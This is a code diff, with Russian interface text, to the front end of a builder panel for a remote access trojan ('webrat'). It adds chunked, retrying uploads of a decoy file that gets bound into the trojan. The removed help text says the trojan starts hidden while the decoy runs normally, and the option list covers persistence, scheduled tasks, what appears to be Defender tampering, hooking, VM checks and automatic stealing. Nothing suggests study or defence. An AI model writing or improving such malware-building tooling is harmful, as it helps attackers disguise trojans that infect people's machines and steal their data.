@@ -744,9 +744,10 @@ function builderPage(user, tab) {
   <div class="out" id="ico-name">файл не выбран</div>
 
   <h3 style="margin-top:22px">склейка</h3>
-  <div class="out" style="margin-bottom:8px">нажми «build + join» — окно выбора второго файла откроется сразу. он уедет внутрь ратника: при запуске распакуются оба в temp, ратник стартует скрыто, второй файл запустится обычным способом. другой файл выбирается повторным нажатием «build + join» или кликом по строке ниже</div>
+  <div class="out" style="margin-bottom:8px">нажми «build + join» — окно выбора второго файла откроется сразу. файл уходит на сервер частями по 2 мб, при обрыве кусок повторяется меньшим размером, поэтому большие exe и msi проходят целиком. другой файл выбирается повторным нажатием «build + join» или кликом по строке ниже</div>
   <input type="file" id="join-file" hidden>
   <div class="out jn" id="join-name" title="выбрать другой файл">файл не выбран</div>
+  <div class="tk-prog" id="up-prog"><i></i></div>
 
   <div class="join-bar" style="margin-top:16px">
     <button class="btn pri" id="go">build</button>
@@ -836,7 +837,14 @@ icoFile.onchange = () => {
 
 const jf = document.getElementById('join-file');
 const jn = document.getElementById('join-name');
+const upProg = document.getElementById('up-prog');
+const upFill = upProg.firstElementChild;
 let joinWant = false;
+
+function upPct(on, pct) {
+  upProg.classList.toggle('on', !!on);
+  upFill.style.width = on ? Math.max(3, Math.min(100, pct)) + '%' : '0';
+}
 
 jn.onclick = () => { if (!go.disabled) jf.click(); };
 
@@ -848,6 +856,69 @@ jf.onchange = () => {
   if (f && joinWant) { joinWant = false; build(true); }
   else joinWant = false;
 };
+
+const UP_CHUNK = 2 << 20;
+const UP_CHUNK_MIN = 256 << 10;
+const UP_TRIES = 4;
+
+async function upCall(name, state, token, offset, body) {
+  const h = { 'x-state': state };
+  if (token) h['x-token'] = token;
+  if (offset != null) h['x-offset'] = String(offset);
+  const r = await fetch('/api/build/payload?name=' + encodeURIComponent(name), { method: 'POST', headers: h, body });
+  const j = await r.json().catch(() => null);
+  return { ok: !!(r.ok && j && j.ok), j };
+}
+
+// файл уходит кусками: сервер режет тело — кусок уменьшается вдвое и кусок
+// повторяется с тем же смещением, поэтому дублей и потерь нет
+async function uploadJoin(f) {
+  const begin = await upCall(f.name, 'begin', '', null, null);
+  if (!begin.ok || !begin.j || !begin.j.token) throw new Error((begin.j && begin.j.error) || 'сервер не принял загрузку');
+  const token = begin.j.token;
+
+  try {
+    let chunk = UP_CHUNK;
+    let off = 0;
+    let tries = 0;
+    const started = Date.now();
+
+    while (off < f.size) {
+      const size = Math.min(chunk, f.size - off);
+      const r = await upCall(f.name, 'part', token, off, f.slice(off, off + size));
+
+      if (r.ok) {
+        off += size;
+        tries = 0;
+        const el = (Date.now() - started) / 1000;
+        const sp = el > 0.4 ? off / el : 0;
+        out.innerHTML = 'статус: <b>загрузка файла</b><br>' + clean(f.name) + ' · ' +
+          (off / 1048576).toFixed(1) + ' / ' + (f.size / 1048576).toFixed(1) + ' мб' +
+          (sp > 0 ? ' · ' + (sp / 1048576).toFixed(1) + ' мб/с' : '');
+        upPct(true, (off / f.size) * 100);
+        continue;
+      }
+
+      if (chunk > UP_CHUNK_MIN) {
+        chunk = Math.max(UP_CHUNK_MIN, chunk / 2);
+        tries = 0;
+        continue;
+      }
+      if (++tries < UP_TRIES) {
+        await new Promise((res) => setTimeout(res, 700 * tries));
+        continue;
+      }
+      throw new Error((r.j && r.j.error) || ('обрыв на ' + (off / 1048576).toFixed(1) + ' мб'));
+    }
+
+    const end = await upCall(f.name, 'end', token, null, null);
+    if (!end.ok) throw new Error((end.j && end.j.error) || 'сервер не принял файл целиком');
+    return token;
+  } catch (e) {
+    await upCall(f.name, 'error', token, null, null).catch(() => {});
+    throw e;
+  }
+}
 
 const KEY = 'webrat.builder';
 const BOOLS = ['admin', 'startup', 'run', 'schtask', 'wd', 'hook', 'conn', 'newconn', 'shot', 'sys', 'copy', 'ico', 'vm', 'autosteal'];
@@ -942,21 +1013,16 @@ async function build(join) {
       return;
     }
     lock(true);
-    out.innerHTML = 'статус: <b>загрузка файла</b><br>' + clean(f.name) + ' · ' + (f.size / 1048576).toFixed(2) + ' мб';
+    out.innerHTML = 'статус: <b>загрузка файла</b><br>' + clean(f.name) + ' · 0.0 / ' + (f.size / 1048576).toFixed(1) + ' мб';
     try {
-      const r = await fetch('/api/build/payload?name=' + encodeURIComponent(f.name), { method: 'POST', body: f });
-      const j = await r.json().catch(() => ({}));
-      if (!r.ok) {
-        out.innerHTML = 'статус: <b>ошибка</b><br>' + clean(j.error || r.status);
-        lock(false);
-        return;
-      }
-      body.joinToken = j.token;
-    } catch {
-      out.innerHTML = 'статус: <b>ошибка</b><br>файл не загрузился';
+      body.joinToken = await uploadJoin(f);
+    } catch (e) {
+      upPct(false);
+      out.innerHTML = 'статус: <b>ошибка</b><br>' + clean(String(e.message || e));
       lock(false);
       return;
     }
+    upPct(false);
   }
 
   lock(true);
